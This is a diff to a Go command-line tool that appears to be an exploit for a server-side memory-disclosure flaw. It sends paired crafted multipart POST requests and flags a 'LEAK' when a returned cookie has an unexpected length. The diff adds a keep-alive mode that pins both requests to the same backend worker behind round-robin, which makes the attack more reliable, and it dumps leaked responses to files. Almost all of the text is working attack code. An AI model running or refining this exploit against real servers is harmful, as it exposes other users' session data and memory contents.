@@ -6,12 +6,14 @@
 package main
 
 import (
+	"bufio"
 	"crypto/tls"
 	"encoding/binary"
 	"flag"
 	"fmt"
 	"io"
 	"net"
+	"net/http"
 	"os"
 	"strings"
 	"time"
@@ -107,17 +109,82 @@ func buildB(c config) string {
 	return buildMultipart(parts, strings.Repeat("B", 10))
 }
 
+// kaPair sends A and B over one connection, which pins both to the same
+// worker when the instance fronts several with round-robin.
+func kaPair(c config) (string, string, error) {
+	conn, err := dialC(c)
+	if err != nil {
+		return "", "", err
+	}
+	defer conn.Close()
+	rw := bufio.NewReadWriter(bufio.NewReader(conn), bufio.NewWriter(conn))
+	aResp, err := sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
+	if err != nil {
+		return "", "", fmt.Errorf("A: %w", err)
+	}
+	time.Sleep(200 * time.Millisecond)
+	bResp, err := sendReq(c, conn, rw, buildB(c), strings.Repeat("B", 10), extraCookies(c), true)
+	if err != nil {
+		return aResp, "", fmt.Errorf("B: %w", err)
+	}
+	return aResp, bResp, nil
+}
+
+func sendReq(c config, conn net.Conn, rw *bufio.ReadWriter, body, boundary, cookie string, keepalive bool) (string, error) {
+	_ = conn.SetDeadline(time.Now().Add(c.timeout))
+	ca := "close"
+	if keepalive {
+		ca = "keep-alive"
+	}
+	req := "POST " + c.path + c.query + " HTTP/1.1\r\nHost: " +
+		net.JoinHostPort(c.host, fmt.Sprint(c.port)) + "\r\n"
+	if cookie != "" {
+		req += "Cookie: " + cookie + "\r\n"
+	}
+	req += "Content-Type: multipart/form-data; boundary=" + boundary +
+		"\r\nContent-Length: " + fmt.Sprint(len(body)) +
+		"\r\nConnection: " + ca + "\r\n\r\n" + body
+	if _, err := rw.WriteString(req); err != nil {
+		return "", err
+	}
+	if err := rw.Flush(); err != nil {
+		return "", err
+	}
+	hr, err := http.ReadResponse(rw.Reader, &http.Request{Method: "POST"})
+	if err != nil {
+		return "", err
+	}
+	defer hr.Body.Close()
+	b, err := io.ReadAll(io.LimitReader(hr.Body, 1<<24))
+	if err != nil {
+		return "", err
+	}
+	var sb strings.Builder
+	sb.WriteString("HTTP/1.1 " + hr.Status + "\r\n")
+	for k, vs := range hr.Header {
+		for _, v := range vs {
+			sb.WriteString(k + ": " + v + "\r\n")
+		}
+	}
+	sb.WriteString("\r\n")
+	sb.Write(b)
+	return sb.String(), nil
+}
+
+func dialC(c config) (net.Conn, error) {
+	addr := net.JoinHostPort(c.host, fmt.Sprint(c.port))
+	if c.plain {
+		return net.DialTimeout("tcp", addr, c.timeout)
+	}
+	return tls.Dial("tcp", addr, &tls.Config{InsecureSkipVerify: true})
+}
+
 // post sends one multipart body over a fresh connection and returns the raw
 // response bytes.
 func post(c config, body, boundary, cookie string) (string, error) {
 	var conn net.Conn
 	var err error
-	addr := net.JoinHostPort(c.host, fmt.Sprint(c.port))
-	if c.plain {
-		conn, err = net.DialTimeout("tcp", addr, c.timeout)
-	} else {
-		conn, err = tls.Dial("tcp", addr, &tls.Config{InsecureSkipVerify: true})
-	}
+	conn, err = dialC(c)
 	if err != nil {
 		return "", err
 	}
@@ -206,6 +273,7 @@ func main() {
 	flag.IntVar(&c.gLen, "glen", 32, "length of each GET field value on B")
 	flag.IntVar(&c.bcount, "bcount", 1, "B requests to send after each A")
 	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
+	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
 	flag.Parse()
 	c.verbose = *verbose
 	if *emit != "" {
@@ -215,6 +283,33 @@ func main() {
 	}
 
 	for attempt := 1; attempt <= c.retries; attempt++ {
+		if *ka {
+			bc := c
+			bc.query = makeQuery(c)
+			aResp, resp, err := kaPair(bc)
+			if err != nil {
+				fmt.Printf("attempt %d ka: %v\n", attempt, err)
+				continue
+			}
+			if c.dumpA != "" {
+				_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
+			}
+			if c.dump != "" {
+				_ = os.WriteFile(c.dump, []byte(resp), 0o644)
+			}
+			cj := cookie(resp)
+			status := strings.SplitN(resp, "\r\n", 2)[0]
+			fmt.Printf("attempt %d ka: %s bytes=%d cookie=%d decoded=%d\n",
+				attempt, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
+			if len(cj) != 32 && len(cj) != len(c.sid) && cj != "" {
+				if c.verbose {
+					fmt.Printf("cookie: %s\n", cj)
+				}
+				fmt.Println("LEAK")
+				return
+			}
+			continue
+		}
 		aResp, err := post(c, buildA(c), strings.Repeat("S", 17), "")
 		if err != nil {
 			fmt.Printf("attempt %d: A: %v\n", attempt, err)
